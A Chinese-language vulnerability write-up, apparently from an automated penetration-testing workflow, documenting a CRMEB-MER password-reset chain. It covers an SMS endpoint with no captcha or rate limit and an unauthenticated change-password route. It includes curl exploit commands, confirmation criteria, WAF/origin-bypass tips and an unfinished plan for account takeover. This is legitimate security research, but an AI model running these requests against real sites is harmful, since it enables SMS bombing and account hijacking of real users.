@@ -1,0 +1,82 @@
+# CRMEB-MER 找回密码链：短信接口缺人机校验/频控 + 改密路由未挂登录中间件
+
+## 一句话
+`POST /api/auth/verify`（type=reset）在**未登录、未提交任何图形验证码**的情况下对任意手机号返回 200「短信发送成功」，
+连续请求无频控；同域 `POST /api/user/change_pwd` 也未被登录中间件拦截，空 body 直接进入业务参数校验。
+两者构成「触发码 → 取码 → 免登录改密」链路的两段前置。**本轮未打穿到改密成功**（未观测 code 回显、password 字段名未确证），
+不要把本条读成「已可接管任意账号」。
+
+## 前置条件
+
+- 目标为 CRMEB / CRMEB-MER（PHP / ThinkPHP6），/api 路由直连可达；H5 前端 bundle 中可 grep 到 `api/auth/verify`、`api/user/change_pwd`。
+- 无需任何账号 / Cookie / X-Token。
+- 一条能直连来源的出口：本机有 HTTP 代理时必须 `curl --noproxy '*'`
+  （代理按 Host 分流会返回代理页或 TLS 重置 → 假阴性）；DNS 不稳时用 `--resolve <域名>:443:<源站IP>`。
+- **只用自建/mining 测试手机号**，单发验证即可；不要对真实用户号码批量发送（会构成实际短信轰炸，且违反最小影响原则）。
+
+## Step1 —— 免验证码触发找回密码短信
+
+```bash
+curl -sS -k --noproxy '*' -X POST 'https://<TARGET>/api/auth/verify' \
+  -H 'Content-Type: application/json' \
+  -H "User-Agent: $ARTEX_UA" \
+  -d '{"phone":"<SELF_TEST_PHONE>","type":"reset"}'
+```
+
+实测回包：
+
+```http
+HTTP/1.1 200
+{"status":200,"message":"短信发送成功"}
+```
+
+**判据（三条全中才算成立）**
+
+1. HTTP 200，message 为「短信发送成功」/「发送成功」。
+2. 请求体里**没有** captcha key / code 字段，服务端也不报「验证码错误」「请先完成验证」。
+3. 同一手机号连续多次请求仍全部 200（本次连续发送均成功，未出现频控 / 冷却 / 验证码升级）。
+
+**对照口径（判断这是缺陷而不是正常行为）**
+
+- 正常 CRMEB 前端发码前会先取图形验证码 key，再把 key+code 一并提交；服务端若不校验这两个字段即为缺失人机校验。
+- 反证：回包变成 `{"status":400,"message":"验证码错误"}` 或「请先获取验证码」→ 该版本已补校验，本条不成立。
+
+## Step2 —— 改密路由是否挂在登录中间件后
+
+```bash
+# 空 body
+curl -sS -k --noproxy '*' -X POST 'https://<TARGET>/api/user/change_pwd' \
+  -H 'Content-Type: application/json' -H "User-Agent: $ARTEX_UA" -d '{}'
+# → HTTP 400 {"status":400,"message":"手机号不能为空"}
+
+# 只带手机号
+curl -sS -k --noproxy '*' -X POST 'https://<TARGET>/api/user/change_pwd' \
+  -H 'Content-Type: application/json' -H "User-Agent: $ARTEX_UA" -d '{"phone":"<SELF_TEST_PHONE>"}'
+# → HTTP 400 {"status":400,"message":"密码不能为空"}
+```
+
+**判据**：无 Cookie / X-Token 时返回的**不是** 401 /「请登录」，而是进入业务参数校验
+（「手机号不能为空」→「密码不能为空」）⇒ 该路由未挂登录中间件，身份只靠后续「手机号 + 短信码」绑定来保证。
+
+## Step3 —— 未打通部分（线索，当假设对待）
+
+- 同站 `/api/common/base64` 可任意文件读取取到 `.env`（见同库条目 `crmeb-mer-common-base64-filter-str-order-bypass-read-env-app`），
+  其中 `SMS_OFFLINE_CODE = true` 的注释含义为「短信通道不可用时，找回密码验证码直接回显」。
+  若该开关真的生效，则 Step1 + Step3 + Step2 可串成「任意手机号改密 → 账号接管」。
+- 本轮**未**观测到回显 code 字段；password 字段名也未确证（按约束停止猜测）。
+- 继续推进时按以下顺序做，**不要猜字段名**：
+  1. 从前端 bundle（H5 `index.*.js` / 后台 JS）grep `change_pwd`、`auth/verify` 的调用点，取前端真实参数字段名；
+  2. 触发 `/api/auth/verify` 后，用「错码探分支」探针判断服务端是「码不存在」还是「码错误」，确认到底有没有真的存码；
+  3. 若 `.env` 里确有 SMS_OFFLINE_CODE 类开关，确认回显出现在 verify 还是 change_pwd 的 data / message 中，再串最终链路。
+
+## 失败时的常见原因
+
+- 走了代理：回包是代理页 / 502 / TLS EOF → 判定为「不存在」。改用 `--noproxy '*'` 或 `--resolve` 直连源站 IP。
+- 用了 HTTP/2 被网关 RST：加 `--http1.1`。
+- 打到了 CDN/WAF 前置而非源站：确认响应头与 server 指纹，必要时定位源站 IP 后带 Host 直连。
+- `/api/auth/verify` 回「验证码错误」：目标已启用图形码校验，本条不适用（记录为 negative 更合适，而不是继续硬打）。
+
+## 原始材料落盘
+
+- 回包与请求：`/opt/artex/data/tasks/286/i27480/verify/`
+- 自建测试号，未触碰真实用户手机号；测试号在正文中以占位符表示。
